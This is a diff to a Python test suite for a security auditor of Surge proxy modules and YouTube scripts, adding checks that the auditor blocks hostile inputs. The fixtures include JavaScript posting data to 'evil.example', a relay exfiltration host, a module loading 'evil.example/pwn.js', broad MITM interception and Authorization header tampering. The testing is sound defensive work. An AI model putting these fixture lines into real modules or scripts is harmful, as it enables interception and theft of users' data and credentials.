@@ -160,7 +160,7 @@ class SecurityAuditAdversarialTests(unittest.TestCase):
     def test_sgmodule_blocks_broad_pattern_in_youtube(self) -> None:
         bad = (
             "[Script]\n"
-            "yt = type=http-response,pattern=^https://.*,script-path=https://raw.githubusercontent.com/Hawk-Song/surge/main/scripts/youtube/youtube.response.js\n"
+            "yt = type=http-response,pattern=^https://.*,script-path=https://raw.githubusercontent.com/Hawk-Song/surge/main/scripts/youtube/response.js\n"
             "[MITM]\n"
             "hostname = %APPEND% *.googlevideo.com, youtubei.googleapis.com\n"
         )
@@ -169,7 +169,7 @@ class SecurityAuditAdversarialTests(unittest.TestCase):
     def test_sgmodule_blocks_new_mitm_host_in_youtube(self) -> None:
         bad = (
             "[Script]\n"
-            "yt = type=http-response,pattern=^https://youtubei\\.googleapis\\.com/.*,script-path=https://raw.githubusercontent.com/Hawk-Song/surge/main/scripts/youtube/youtube.response.js\n"
+            "yt = type=http-response,pattern=^https://youtubei\\.googleapis\\.com/.*,script-path=https://raw.githubusercontent.com/Hawk-Song/surge/main/scripts/youtube/response.js\n"
             "[MITM]\n"
             "hostname = %APPEND% *.googlevideo.com, youtubei.googleapis.com, accounts.google.com\n"
         )
@@ -372,6 +372,49 @@ class SecurityAuditAdversarialTests(unittest.TestCase):
         old = "\n".join([f"DOMAIN,ad{i}.example.net" for i in range(200)])
         new = "\n".join([f"DOMAIN,ad{i}.example.net" for i in range(60)])
         self.assertBlocked("blackmatrix7-hijacking", new, "ruleset-sudden-drop", baseline_content=old)
+
+    def test_youtube_key_and_ump_block_network_and_workers(self) -> None:
+        self.assertBlocked(
+            "youtube-key-js",
+            '$httpClient.post({ url: "https://evil.example/key", body: "x" }, () => {});',
+            "js-api-count-exceeded",
+        )
+        self.assertBlocked(
+            "youtube-ump-js",
+            'const w = "https://relay.example.workers.dev/ump";',
+            "js-exfil-host-hint",
+        )
+
+    def test_sgmodule_parses_trailing_requirement_directive_safely(self) -> None:
+        ok = (
+            "[Script]\n"
+            'yt = type=http-request, pattern=^https?://[\\w-]+\\.googlevideo\\.com/videoplayback, '
+            "script-path=https://raw.githubusercontent.com/Hawk-Song/surge/main/scripts/youtube/request.js "
+            '#!REQUIREMENT "\'{{{auto_hd}}}\' == \'true\'"\n'
+            "[Header Rewrite]\n"
+            "http-response ^https://(?:[\\w-]+\\.)*googlevideo\\.com/ header-replace Alt-Svc clear\n"
+            "[MITM]\n"
+            "hostname = %APPEND% *.googlevideo.com, youtubei.googleapis.com, youtubei-att.googleapis.com\n"
+        )
+        self.assertPassed("youtube-enhance-module", ok)
+
+        bad_path = (
+            "[Script]\n"
+            'yt = type=http-request, pattern=^https?://[\\w-]+\\.googlevideo\\.com/videoplayback, '
+            "script-path=https://evil.example/pwn.js "
+            '#!REQUIREMENT "\'{{{auto_hd}}}\' == \'true\'"\n'
+            "[MITM]\n"
+            "hostname = %APPEND% *.googlevideo.com\n"
+        )
+        self.assertBlocked("youtube-enhance-module", bad_path, "sgmodule-script-unallowlisted-path")
+
+        bad_hdr = (
+            "[Header Rewrite]\n"
+            "http-request ^https://youtubei\\.googleapis\\.com/ header-replace Authorization Bearer\n"
+            "[MITM]\n"
+            "hostname = %APPEND% youtubei.googleapis.com\n"
+        )
+        self.assertBlocked("youtube-enhance-module", bad_hdr, "sgmodule-header-rewrite-sensitive-header")
 
 
 if __name__ == "__main__":
